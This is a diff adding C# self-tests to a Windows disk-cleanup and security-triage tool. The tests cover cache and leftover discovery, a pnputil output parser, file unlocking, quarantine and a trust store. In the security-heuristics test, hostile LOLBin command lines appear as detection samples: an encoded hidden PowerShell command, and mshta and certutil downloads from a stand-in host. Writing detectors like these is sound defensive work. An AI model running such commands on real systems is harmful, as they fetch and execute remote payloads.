@@ -1,5 +1,6 @@
 using System;
 using System.Collections.Generic;
+using System.Diagnostics;
 using System.IO;
 using System.Text;
 using System.Threading;
@@ -76,6 +77,27 @@ namespace DiskTriage
 
                 RunTest("18. AppGameSafety: жёсткий блок системных/облачных/контейнерных путей, junction-защита и удаление в песочнице с CSV",
                     delegate { TestAppGameSafetyAndRemoval(sandbox); }, ref passed, ref failed);
+
+                RunTest("19. AutoCacheHunter: Electron/Chromium кэши vs Local Storage/IndexedDB/Cookies, неподтверждённый Cache и дедупликация",
+                    delegate { TestAutoCacheHunter(sandbox); }, ref passed, ref failed);
+
+                RunTest("20. LeftoverHunter: белый список, индекс живых программ, порог свежести (<30/>90 дн) и детекция сохранений",
+                    delegate { TestLeftoverHunter(sandbox); }, ref passed, ref failed);
+
+                RunTest("21. DriverStoreCleaner + CompactOS: RU/EN парсер pnputil, выбор старых дублей, защита FIRMWARE и парсер CompactOS",
+                    delegate { TestDriverStoreAndCompactOs(); }, ref passed, ref failed);
+
+                RunTest("22. SecurityTriage v5 эвристики: Winlogon, IsSuspiciousCommandLine, критические службы/процессы, IFEO и BrowserPolicy",
+                    delegate { TestSecurityTriageV5Heuristics(); }, ref passed, ref failed);
+
+                RunTest("23. FileUnlocker: Restart Manager (собственный PID) и предохранители CanScheduleDeleteOnReboot без MoveFileExW",
+                    delegate { TestFileUnlockerAndRebootGuard(sandbox); }, ref passed, ref failed);
+
+                RunTest("24. QuarantineManager: полный цикл MZ -> DTQ1 + SHA-256 -> RestoreFile + отказ на System32\\notepad.exe",
+                    delegate { TestQuarantineFullCycle(sandbox); }, ref passed, ref failed);
+
+                RunTest("25. TrustStore v5 round-trip: 8 новых постоянных SecurityRemediationKind и запрет для TerminateProcess",
+                    delegate { TestTrustStoreV5RoundTrip(sandbox); }, ref passed, ref failed);
             }
             finally
             {
@@ -1870,6 +1892,537 @@ namespace DiskTriage
                 if (NativeWin32.ExistsSafe(innerJunction))
                 {
                     try { SystemInspectors.RunProcessCapture("cmd.exe", "/c rmdir \"" + innerJunction + "\"", 5000, out cmdOut); } catch { }
+                }
+            }
+        }
+
+        private static void TestAutoCacheHunter(string sandbox)
+        {
+            string root = Path.Combine(sandbox, "autocache_test");
+            string local = Path.Combine(root, "Local");
+            Directory.CreateDirectory(local);
+
+            // 1. UnknownElectronApp: 3 безопасных кэша + 3 защищённых папки с данными
+            string appDir = Path.Combine(local, "UnknownElectronApp");
+            string gpuCache = Path.Combine(appDir, "GPUCache");
+            string codeCache = Path.Combine(appDir, "Code Cache");
+            string cacheData = Path.Combine(appDir, "Cache\\Cache_Data");
+            string localStorage = Path.Combine(appDir, "Local Storage\\leveldb");
+            string indexedDb = Path.Combine(appDir, "IndexedDB");
+            string cookies = Path.Combine(appDir, "Cookies");
+
+            Directory.CreateDirectory(gpuCache);
+            Directory.CreateDirectory(codeCache);
+            Directory.CreateDirectory(cacheData);
+            Directory.CreateDirectory(localStorage);
+            Directory.CreateDirectory(indexedDb);
+            Directory.CreateDirectory(cookies);
+
+            File.WriteAllText(Path.Combine(gpuCache, "shader.bin"), "gpu");
+            File.WriteAllText(Path.Combine(codeCache, "js.bin"), "code");
+            File.WriteAllText(Path.Combine(cacheData, "data_0"), "cache");
+            File.WriteAllText(Path.Combine(localStorage, "0001.ldb"), "secret");
+            File.WriteAllText(Path.Combine(indexedDb, "db.dat"), "secret");
+            File.WriteAllText(Path.Combine(cookies, "cookies.db"), "secret");
+
+            // 2. Неподтверждённый Cache (нет Chromium-соседей и внутренних маркеров)
+            string unconfirmedCache = Path.Combine(local, "RandomCustomTool\\Cache");
+            Directory.CreateDirectory(unconfirmedCache);
+            File.WriteAllText(Path.Combine(unconfirmedCache, "custom.dat"), "data");
+
+            // 3. Уже покрытый существующей категорией путь
+            string coveredApp = Path.Combine(local, "AlreadyCoveredApp");
+            string coveredGpu = Path.Combine(coveredApp, "GPUCache");
+            Directory.CreateDirectory(coveredGpu);
+            File.WriteAllText(Path.Combine(coveredGpu, "shader.bin"), "covered");
+
+            List<CleanupTarget> found = AutoCacheHunter.DiscoverInRoots(
+                new List<string> { local },
+                new List<string> { coveredGpu });
+
+            if (found.Count != 3)
+            {
+                throw new Exception("AutoCacheHunter должен найти ровно 3 безопасных кэша, найдено: " + found.Count);
+            }
+
+            HashSet<string> foundPaths = new HashSet<string>(StringComparer.OrdinalIgnoreCase);
+            for (int i = 0; i < found.Count; i++)
+            {
+                foundPaths.Add(found[i].Path.TrimEnd('\\'));
+            }
+
+            if (!foundPaths.Contains(gpuCache) || !foundPaths.Contains(codeCache) || !foundPaths.Contains(cacheData))
+            {
+                throw new Exception("AutoCacheHunter не нашёл один из 3 ожидаемых кэшей (GPUCache / Code Cache / Cache\\Cache_Data).");
+            }
+            if (foundPaths.Contains(localStorage) || foundPaths.Contains(indexedDb) || foundPaths.Contains(cookies) ||
+                foundPaths.Contains(unconfirmedCache) || foundPaths.Contains(coveredGpu))
+            {
+                throw new Exception("AutoCacheHunter захватил запрещённый, неподтверждённый или уже покрытый путь!");
+            }
+        }
+
+        private static void TestLeftoverHunter(string sandbox)
+        {
+            if (!LeftoverHunter.IsWhitelistedFolderName("Microsoft") || !LeftoverHunter.IsWhitelistedFolderName("NVIDIA"))
+            {
+                throw new Exception("Microsoft и NVIDIA обязаны быть в белом списке LeftoverHunter.");
+            }
+            if (LeftoverHunter.IsWhitelistedFolderName("OrphanedTestApp_XYZ"))
+            {
+                throw new Exception("Обычное имя папки не должно попадать в белый список LeftoverHunter.");
+            }
+
+            string root = Path.Combine(sandbox, "leftover_test\\Local");
+            Directory.CreateDirectory(root);
+
+            byte[] payload = new byte[4096];
+            DateTime old120 = DateTime.UtcNow.AddDays(-120);
+            DateTime old60 = DateTime.UtcNow.AddDays(-60);
+            DateTime fresh5 = DateTime.UtcNow.AddDays(-5);
+
+            // Белый список
+            string msDir = Path.Combine(root, "Microsoft");
+            Directory.CreateDirectory(msDir);
+            string msFile = Path.Combine(msDir, "a.bin");
+            File.WriteAllBytes(msFile, payload);
+            File.SetLastWriteTimeUtc(msFile, old120);
+
+            string nvDir = Path.Combine(root, "NVIDIA");
+            Directory.CreateDirectory(nvDir);
+            string nvFile = Path.Combine(nvDir, "b.bin");
+            File.WriteAllBytes(nvFile, payload);
+            File.SetLastWriteTimeUtc(nvFile, old120);
+
+            // Живая программа (в индексе aliveTokens)
+            string aliveDir = Path.Combine(root, "ActiveStudioPro");
+            Directory.CreateDirectory(aliveDir);
+            string aliveFile = Path.Combine(aliveDir, "c.bin");
+            File.WriteAllBytes(aliveFile, payload);
+            File.SetLastWriteTimeUtc(aliveFile, old120);
+
+            // Свежий хвост (< 30 дн) — должен отсекаться
+            string freshDir = Path.Combine(root, "FreshAppCandidate");
+            Directory.CreateDirectory(freshDir);
+            string freshFile = Path.Combine(freshDir, "d.bin");
+            File.WriteAllBytes(freshFile, payload);
+            File.SetLastWriteTimeUtc(freshFile, fresh5);
+
+            // Старый хвост (> 90 дн + артефакт .log) — High confidence, без сохранений
+            string highDir = Path.Combine(root, "OldDeadApp");
+            Directory.CreateDirectory(Path.Combine(highDir, "Logs"));
+            string highFile = Path.Combine(highDir, "Logs\\app.log");
+            File.WriteAllBytes(highFile, payload);
+            File.SetLastWriteTimeUtc(highFile, old120);
+
+            // Хвост с сохранениями (60 дн + Saves\slot1.sav) — Medium confidence, HasSavesWarning=true
+            string saveDir = Path.Combine(root, "OldIndieGame");
+            Directory.CreateDirectory(Path.Combine(saveDir, "Saves"));
+            string saveFile = Path.Combine(saveDir, "Saves\\slot1.sav");
+            File.WriteAllBytes(saveFile, payload);
+            File.SetLastWriteTimeUtc(saveFile, old60);
+
+            HashSet<string> alive = new HashSet<string>(StringComparer.OrdinalIgnoreCase);
+            alive.Add("ActiveStudioPro");
+
+            List<LeftoverEntry> found = LeftoverHunter.ScanDirectoriesForTest(
+                new List<string> { root },
+                alive,
+                1024,
+                30,
+                CancellationToken.None);
+
+            if (found.Count != 2)
+            {
+                throw new Exception("LeftoverHunter должен найти ровно 2 хвоста (OldDeadApp и OldIndieGame), найдено: " + found.Count);
+            }
+
+            LeftoverEntry deadApp = null;
+            LeftoverEntry indieGame = null;
+            for (int i = 0; i < found.Count; i++)
+            {
+                if (string.Equals(found[i].FolderName, "OldDeadApp", StringComparison.OrdinalIgnoreCase)) deadApp = found[i];
+                if (string.Equals(found[i].FolderName, "OldIndieGame", StringComparison.OrdinalIgnoreCase)) indieGame = found[i];
+            }
+
+            if (deadApp == null || !string.Equals(deadApp.Confidence, "High", StringComparison.Ordinal) || deadApp.HasSavesWarning)
+            {
+                throw new Exception("OldDeadApp должен иметь Confidence=High и HasSavesWarning=false.");
+            }
+            if (indieGame == null || !indieGame.HasSavesWarning)
+            {
+                throw new Exception("OldIndieGame обязан иметь HasSavesWarning=true (Saves\\slot1.sav).");
+            }
+        }
+
+        private static void TestDriverStoreAndCompactOs()
+        {
+            string mockEn =
+                "Microsoft PnP Utility\r\n\r\n" +
+                "Published Name:     oem48.inf\r\n" +
+                "Original Name:      nv_dispi.inf\r\n" +
+                "Provider Name:      NVIDIA\r\n" +
+                "Class Name:         Display\r\n" +
+                "Class GUID:         {4d36e968-e325-11ce-bfc1-08002be10318}\r\n" +
+                "Driver Version:     01/15/2026 32.0.15.6603\r\n\r\n" +
+                "Published Name:     oem12.inf\r\n" +
+                "Original Name:      nv_dispi.inf\r\n" +
+                "Provider Name:      NVIDIA\r\n" +
+                "Class Name:         Display\r\n" +
+                "Class GUID:         {4d36e968-e325-11ce-bfc1-08002be10318}\r\n" +
+                "Driver Version:     05/10/2024 31.0.15.5244\r\n\r\n" +
+                "Published Name:     oem99.inf\r\n" +
+                "Original Name:      usbprint.inf\r\n" +
+                "Provider Name:      PrinterVendor\r\n" +
+                "Class Name:         Printer\r\n" +
+                "Class GUID:         {4d36e979-e325-11ce-bfc1-08002be10318}\r\n" +
+                "Driver Version:     03/01/2022 10.0.19041.1\r\n\r\n" +
+                "Published Name:     oem55.inf\r\n" +
+                "Original Name:      bios_fw.inf\r\n" +
+                "Provider Name:      VendorBIOS\r\n" +
+                "Class Name:         Firmware\r\n" +
+                "Class GUID:         {f2e7dd72-6468-4e36-b6f1-6488f42c1b52}\r\n" +
+                "Driver Version:     01/01/2023 1.0.0.1\r\n\r\n" +
+                "Published Name:     oem56.inf\r\n" +
+                "Original Name:      bios_fw.inf\r\n" +
+                "Provider Name:      VendorBIOS\r\n" +
+                "Class Name:         Firmware\r\n" +
+                "Class GUID:         {f2e7dd72-6468-4e36-b6f1-6488f42c1b52}\r\n" +
+                "Driver Version:     01/01/2025 2.0.0.1\r\n";
+
+            string mockRu =
+                "Утилита Microsoft PnP\r\n\r\n" +
+                "Опубликованное имя:     oem48.inf\r\n" +
+                "Исходное имя:           nv_dispi.inf\r\n" +
+                "Имя поставщика:         NVIDIA\r\n" +
+                "Имя класса:             Display\r\n" +
+                "GUID класса:            {4d36e968-e325-11ce-bfc1-08002be10318}\r\n" +
+                "Версия драйвера:        15.01.2026 32.0.15.6603\r\n\r\n" +
+                "Опубликованное имя:     oem12.inf\r\n" +
+                "Исходное имя:           nv_dispi.inf\r\n" +
+                "Имя поставщика:         NVIDIA\r\n" +
+                "Имя класса:             Display\r\n" +
+                "GUID класса:            {4d36e968-e325-11ce-bfc1-08002be10318}\r\n" +
+                "Версия драйвера:        10.05.2024 31.0.15.5244\r\n\r\n" +
+                "Опубликованное имя:     oem99.inf\r\n" +
+                "Исходное имя:           usbprint.inf\r\n" +
+                "Имя поставщика:         PrinterVendor\r\n" +
+                "Имя класса:             Printer\r\n" +
+                "GUID класса:            {4d36e979-e325-11ce-bfc1-08002be10318}\r\n" +
+                "Версия драйвера:        01.03.2022 10.0.19041.1\r\n\r\n" +
+                "Опубликованное имя:     oem55.inf\r\n" +
+                "Исходное имя:           bios_fw.inf\r\n" +
+                "Имя поставщика:         VendorBIOS\r\n" +
+                "Имя класса:             Firmware\r\n" +
+                "GUID класса:            {f2e7dd72-6468-4e36-b6f1-6488f42c1b52}\r\n" +
+                "Версия драйвера:        01.01.2023 1.0.0.1\r\n\r\n" +
+                "Опубликованное имя:     oem56.inf\r\n" +
+                "Исходное имя:           bios_fw.inf\r\n" +
+                "Имя поставщика:         VendorBIOS\r\n" +
+                "Имя класса:             Firmware\r\n" +
+                "GUID класса:            {f2e7dd72-6468-4e36-b6f1-6488f42c1b52}\r\n" +
+                "Версия драйвера:        01.01.2025 2.0.0.1\r\n";
+
+            HashSet<string> active = new HashSet<string>(StringComparer.OrdinalIgnoreCase);
+            active.Add("oem48.inf");
+
+            string[] samples = new string[] { mockEn, mockRu };
+            for (int s = 0; s < samples.Length; s++)
+            {
+                List<DriverPackageEntry> parsed = DriverStoreCleaner.ParsePnpUtilOutput(samples[s]);
+                if (parsed.Count != 5)
+                {
+                    throw new Exception("ParsePnpUtilOutput ожидал 5 пакетов, получил: " + parsed.Count);
+                }
+
+                List<DriverPackageEntry> safe = DriverStoreCleaner.SelectSafeOldDuplicates(parsed, active);
+                if (safe.Count != 1 || !string.Equals(safe[0].PublishedName, "oem12.inf", StringComparison.OrdinalIgnoreCase))
+                {
+                    throw new Exception("SelectSafeOldDuplicates обязан выбрать строго oem12.inf, выбрано: " + safe.Count);
+                }
+            }
+
+            string status;
+            if (DriverStoreCleaner.ParseCompactOsQueryOutput("The system is in the Compact state.", out status) != CompactOsState.Compact)
+                throw new Exception("CompactOS EN Compact не распознан.");
+            if (DriverStoreCleaner.ParseCompactOsQueryOutput("The system is not in the Compact state.", out status) != CompactOsState.NotCompact)
+                throw new Exception("CompactOS EN NotCompact не распознан.");
+            if (DriverStoreCleaner.ParseCompactOsQueryOutput("The system is not in the Compact state because Windows has determined that it is not beneficial for this system.", out status) != CompactOsState.NotBeneficial)
+                throw new Exception("CompactOS EN NotBeneficial не распознан.");
+            if (DriverStoreCleaner.ParseCompactOsQueryOutput("Система находится в сжатом состоянии.", out status) != CompactOsState.Compact)
+                throw new Exception("CompactOS RU Compact не распознан.");
+            if (DriverStoreCleaner.ParseCompactOsQueryOutput("Система не находится в сжатом состоянии.", out status) != CompactOsState.NotCompact)
+                throw new Exception("CompactOS RU NotCompact не распознан.");
+            if (DriverStoreCleaner.ParseCompactOsQueryOutput("Сжатие нецелесообразно для этой системы.", out status) != CompactOsState.NotBeneficial)
+                throw new Exception("CompactOS RU NotBeneficial не распознан.");
+        }
+
+        private static void TestSecurityTriageV5Heuristics()
+        {
+            string shellIssue, uiIssue;
+            if (!SecurityTriage.AnalyzeWinlogonValues("explorer.exe", @"C:\Windows\system32\userinit.exe,", out shellIssue, out uiIssue))
+            {
+                throw new Exception("Эталонные значения Winlogon не должны давать замечаний.");
+            }
+            if (SecurityTriage.AnalyzeWinlogonValues("explorer.exe, evil.exe", @"C:\Windows\system32\userinit.exe, C:\Temp\drop.exe", out shellIssue, out uiIssue) ||
+                string.IsNullOrEmpty(shellIssue) || string.IsNullOrEmpty(uiIssue))
+            {
+                throw new Exception("Подменённые Winlogon Shell и Userinit обязаны детектироваться.");
+            }
+
+            if (!SecurityTriage.IsSuspiciousCommandLine("powershell.exe -nop -w hidden -enc SQBFAFgA") ||
+                !SecurityTriage.IsSuspiciousCommandLine("mshta http://bad.example/p.hta") ||
+                !SecurityTriage.IsSuspiciousCommandLine("certutil -urlcache -f http://bad.example/a.exe") ||
+                !SecurityTriage.IsSuspiciousCommandLine(@"rundll32.exe C:\ProgramData\x.dll,Entry"))
+            {
+                throw new Exception("IsSuspiciousCommandLine пропустил опасную LOLBin-команду.");
+            }
+            if (SecurityTriage.IsSuspiciousCommandLine(@"C:\Program Files\MyApp\app.exe --minimized"))
+            {
+                throw new Exception("IsSuspiciousCommandLine дал ложное срабатывание на обычную команду.");
+            }
+
+            if (!SecurityTriage.IsCriticalWindowsService("WinDefend") ||
+                !SecurityTriage.IsCriticalWindowsService("RpcSs") ||
+                !SecurityTriage.IsCriticalWindowsService("EventLog") ||
+                SecurityTriage.IsCriticalWindowsService("SuspiciousMinerSvc"))
+            {
+                throw new Exception("IsCriticalWindowsService работает некорректно.");
+            }
+
+            if (!FileUnlocker.IsCriticalSystemProcess("lsass.exe", 700) ||
+                !FileUnlocker.IsCriticalSystemProcess("csrss", 500) ||
+                !FileUnlocker.IsCriticalSystemProcess("System", 4) ||
+                !FileUnlocker.IsCriticalSystemProcess("anything", Process.GetCurrentProcess().Id) ||
+                FileUnlocker.IsCriticalSystemProcess("notepad.exe", 999999))
+            {
+                throw new Exception("IsCriticalSystemProcess работает некорректно.");
+            }
+
+            string subKey;
+            if (!SecurityTriage.IsAllowedIfeoKey(@"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\taskmgr.exe", out subKey) ||
+                !SecurityTriage.IsAllowedIfeoKey(@"HKLM\SOFTWARE\WOW6432Node\Microsoft\Windows NT\CurrentVersion\SilentProcessExit\cmd.exe", out subKey) ||
+                SecurityTriage.IsAllowedIfeoKey(@"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\taskmgr.exe\Nested", out subKey) ||
+                SecurityTriage.IsAllowedIfeoKey(@"HKLM\SYSTEM\CurrentControlSet\Services\WinDefend", out subKey))
+            {
+                throw new Exception("IsAllowedIfeoKey работает некорректно.");
+            }
+
+            RegistryHive hive;
+            if (!SecurityTriage.IsAllowedBrowserPolicyKey(@"HKLM\SOFTWARE\Policies\Google\Chrome\ExtensionInstallForcelist", out hive, out subKey) ||
+                hive != RegistryHive.LocalMachine ||
+                !SecurityTriage.IsAllowedBrowserPolicyKey(@"HKCU\SOFTWARE\Policies\Microsoft\Edge\ExtensionInstallForcelist", out hive, out subKey) ||
+                hive != RegistryHive.CurrentUser ||
+                SecurityTriage.IsAllowedBrowserPolicyKey(@"HKLM\SOFTWARE\Policies\Google\Chrome", out hive, out subKey))
+            {
+                throw new Exception("IsAllowedBrowserPolicyKey работает некорректно.");
+            }
+        }
+
+        private static void TestFileUnlockerAndRebootGuard(string sandbox)
+        {
+            string dir = Path.Combine(sandbox, "unlocker_test");
+            string realTargetDir = Path.Combine(dir, "real_dir");
+            string linkDir = Path.Combine(dir, "link_dir");
+            Directory.CreateDirectory(realTargetDir);
+
+            string lockedFile = Path.Combine(realTargetDir, "locked_sample.dat");
+            File.WriteAllText(lockedFile, "lock-test-data");
+
+            int selfPid = Process.GetCurrentProcess().Id;
+            bool foundSelf = false;
+            bool selfMarkedCritical = false;
+
+            using (FileStream fs = new FileStream(lockedFile, FileMode.Open, FileAccess.ReadWrite, FileShare.None))
+            {
+                List<LockingProcessInfo> lockers = FileUnlocker.GetLockingProcesses(lockedFile);
+                for (int i = 0; i < lockers.Count; i++)
+                {
+                    if (lockers[i].Pid == selfPid)
+                    {
+                        foundSelf = true;
+                        selfMarkedCritical = lockers[i].IsCriticalSystem;
+                        break;
+                    }
+                }
+            }
+
+            if (!foundSelf)
+            {
+                throw new Exception("Restart Manager (GetLockingProcesses) не обнаружил собственный PID, удерживающий файл.");
+            }
+            if (!selfMarkedCritical)
+            {
+                throw new Exception("Собственный процесс обязан помечаться как IsCriticalSystem=true.");
+            }
+
+            string reason;
+            if (FileUnlocker.CanScheduleDeleteOnReboot(@"C:\Windows\System32\cmd.exe", out reason))
+            {
+                throw new Exception("CanScheduleDeleteOnReboot обязан отклонять C:\\Windows\\System32\\cmd.exe!");
+            }
+
+            string desktopFake = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.DesktopDirectory), "do_not_delete.txt");
+            if (FileUnlocker.CanScheduleDeleteOnReboot(desktopFake, out reason))
+            {
+                throw new Exception("CanScheduleDeleteOnReboot обязан отклонять файлы на Desktop!");
+            }
+
+            if (!FileUnlocker.CanScheduleDeleteOnReboot(lockedFile, out reason))
+            {
+                throw new Exception("CanScheduleDeleteOnReboot неожиданно отклонил обычный тестовый файл: " + reason);
+            }
+
+            string cmdOut;
+            try
+            {
+                SystemInspectors.RunProcessCapture("cmd.exe", "/c mklink /J \"" + linkDir + "\" \"" + realTargetDir + "\"", 5000, out cmdOut);
+                string fileViaLink = Path.Combine(linkDir, "locked_sample.dat");
+                if (NativeWin32.HasReparsePointInPath(fileViaLink) &&
+                    FileUnlocker.CanScheduleDeleteOnReboot(fileViaLink, out reason))
+                {
+                    throw new Exception("CanScheduleDeleteOnReboot обязан отклонять путь через junction/симлинк!");
+                }
+            }
+            finally
+            {
+                if (NativeWin32.ExistsSafe(linkDir))
+                {
+                    try { SystemInspectors.RunProcessCapture("cmd.exe", "/c rmdir \"" + linkDir + "\"", 5000, out cmdOut); } catch { }
+                }
+            }
+        }
+
+        private static void TestQuarantineFullCycle(string sandbox)
+        {
+            string dir = Path.Combine(sandbox, "quarantine_test");
+            string qDir = Path.Combine(dir, "qstore");
+            Directory.CreateDirectory(dir);
+
+            string fakeExe = Path.Combine(dir, "fake_threat.exe");
+            byte[] originalBytes = new byte[128];
+            originalBytes[0] = (byte)'M';
+            originalBytes[1] = (byte)'Z';
+            for (int i = 2; i < originalBytes.Length; i++)
+            {
+                originalBytes[i] = (byte)((i * 37) & 0xFF);
+            }
+            File.WriteAllBytes(fakeExe, originalBytes);
+
+            string sysReason;
+            if (QuarantineManager.CanQuarantineFile(@"C:\Windows\System32\notepad.exe", out sysReason))
+            {
+                throw new Exception("QuarantineManager обязан отклонять C:\\Windows\\System32\\notepad.exe!");
+            }
+
+            QuarantineEntry entry;
+            string msg;
+            if (!QuarantineManager.QuarantineFile(fakeExe, qDir, "Тест", "Фиктивная угроза", "UnitTest", out entry, out msg) || entry == null)
+            {
+                throw new Exception("QuarantineFile завершился ошибкой: " + msg);
+            }
+
+            if (File.Exists(fakeExe))
+            {
+                throw new Exception("Оригинальный файл должен быть удалён после помещения в Карантин.");
+            }
+            if (!File.Exists(entry.QuarantinePath) || !File.Exists(entry.MetaPath))
+            {
+                throw new Exception("Файлы .quarantine и .meta обязаны существовать.");
+            }
+
+            byte[] qBytes = File.ReadAllBytes(entry.QuarantinePath);
+            if (qBytes.Length != originalBytes.Length + 4 ||
+                qBytes[0] != (byte)'D' || qBytes[1] != (byte)'T' || qBytes[2] != (byte)'Q' || qBytes[3] != (byte)'1')
+            {
+                throw new Exception("Файл в Карантине обязан иметь заголовок DTQ1 и корректную длину.");
+            }
+            if (string.IsNullOrEmpty(entry.Sha256) || entry.Sha256.Length != 64)
+            {
+                throw new Exception("В метаданных Карантина отсутствует корректный SHA-256.");
+            }
+
+            List<QuarantineEntry> listed = QuarantineManager.ListEntries(qDir);
+            if (listed.Count != 1 || !string.Equals(listed[0].Sha256, entry.Sha256, StringComparison.OrdinalIgnoreCase))
+            {
+                throw new Exception("ListEntries не вернул сохранённую запись Карантина.");
+            }
+
+            if (!QuarantineManager.RestoreFile(listed[0], out msg))
+            {
+                throw new Exception("RestoreFile завершился ошибкой: " + msg);
+            }
+
+            if (!File.Exists(fakeExe))
+            {
+                throw new Exception("Восстановленный файл не найден по исходному пути.");
+            }
+            byte[] restoredBytes = File.ReadAllBytes(fakeExe);
+            if (restoredBytes.Length != originalBytes.Length)
+            {
+                throw new Exception("Размер восстановленного файла не совпадает с оригиналом.");
+            }
+            for (int i = 0; i < originalBytes.Length; i++)
+            {
+                if (restoredBytes[i] != originalBytes[i])
+                {
+                    throw new Exception("Побайтовое расхождение при восстановлении из Карантина на позиции " + i);
+                }
+            }
+        }
+
+        private static void TestTrustStoreV5RoundTrip(string sandbox)
+        {
+            SecurityRemediationKind[] newKinds = new SecurityRemediationKind[]
+            {
+                SecurityRemediationKind.RemoveWmiSubscription,
+                SecurityRemediationKind.RemoveIfeoHijack,
+                SecurityRemediationKind.RestoreWinlogonValue,
+                SecurityRemediationKind.ClearAppInitDlls,
+                SecurityRemediationKind.DisableSuspiciousService,
+                SecurityRemediationKind.RemoveBrowserForceExtension,
+                SecurityRemediationKind.DisableSystemProxy,
+                SecurityRemediationKind.QuarantineFile
+            };
+
+            List<string> expectedKeys = new List<string>();
+            for (int i = 0; i < newKinds.Length; i++)
+            {
+                if (!TrustStore.IsTrustableKind(newKinds[i]))
+                {
+                    throw new Exception("TrustStore.IsTrustableKind должен разрешать " + newKinds[i]);
+                }
+
+                SecurityFinding f = new SecurityFinding();
+                f.RemediationKind = newKinds[i];
+                f.RemediationTarget = "Target_" + i;
+                f.RemediationSubTarget = "Sub_" + i;
+                string key = TrustStore.BuildKey(f);
+                if (string.IsNullOrEmpty(key))
+                {
+                    throw new Exception("TrustStore.BuildKey вернул пустой ключ для " + newKinds[i]);
+                }
+                expectedKeys.Add(key);
+            }
+
+            if (TrustStore.IsTrustableKind(SecurityRemediationKind.TerminateProcess))
+            {
+                throw new Exception("TerminateProcess обязан оставаться не-доверяемым (PID эфемерен)!");
+            }
+
+            string trustIni = Path.Combine(sandbox, "trust_v5_test.ini");
+            TrustStore.Save(trustIni, expectedKeys);
+            HashSet<string> loaded = TrustStore.Load(trustIni);
+
+            if (loaded.Count != expectedKeys.Count)
+            {
+                throw new Exception("TrustStore round-trip: ожидалось " + expectedKeys.Count + " записей, загружено: " + loaded.Count);
+            }
+            for (int i = 0; i < expectedKeys.Count; i++)
+            {
+                if (!loaded.Contains(expectedKeys[i]))
+                {
+                    throw new Exception("TrustStore round-trip потерял ключ: " + expectedKeys[i]);
                 }
             }
         }
